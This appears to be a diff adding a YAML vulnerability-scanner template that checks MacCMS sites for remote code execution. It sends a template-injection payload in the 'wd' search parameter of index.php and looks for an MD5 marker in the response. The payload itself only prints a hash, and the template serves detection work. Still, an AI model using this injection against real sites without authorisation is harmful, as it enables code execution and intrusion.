@@ -1,0 +1,20 @@
+id: maccms-rce
+info:
+    name: maccms-rce
+    author: xlens
+    severity: high
+    reference:
+        - https://www.cnblogs.com/test404/p/7397755.html
+    tags: xlens-seed,maccms-rce
+variables:
+    r: '{{rand_int(800000000,1000000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/index.php?m=vod-search&wd={if-A:printf(md5({{r}}))}{endif-A}'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(md5(to_string(r))))
